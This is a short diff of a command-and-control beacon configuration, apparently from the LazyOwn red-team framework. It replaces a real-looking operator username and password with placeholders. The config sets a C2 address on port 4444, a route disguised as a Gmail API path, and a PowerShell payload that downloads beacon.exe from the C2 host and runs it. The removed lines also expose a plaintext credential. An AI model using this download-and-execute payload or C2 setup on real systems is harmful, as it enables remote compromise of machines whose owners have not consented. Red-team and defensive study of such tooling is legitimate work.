@@ -12,8 +12,8 @@
     "maleable_route": "/gmail/v1/users/",
     "url": "https://192.168.122.1:4444",
     "sleep": "6",
-    "username": "operator_jq81whcp",
-    "password": "i*SdX)HN@lTfY+sNCEe1",
+    "username": "CHANGE_ME_C2_USER",
+    "password": "CHANGE_ME_C2_PASS",
     "working_path": "/home/grisun0/LazyOwn/external/.exploit/beacon",
     "payload": "powershell -c 'Invoke-WebRequest 'http://192.168.122.1/beacon.exe' -OutFile 'beacon.exe'; Start-Process 'beacon.exe''",
     "created": "2027-01-01 19:30:35"
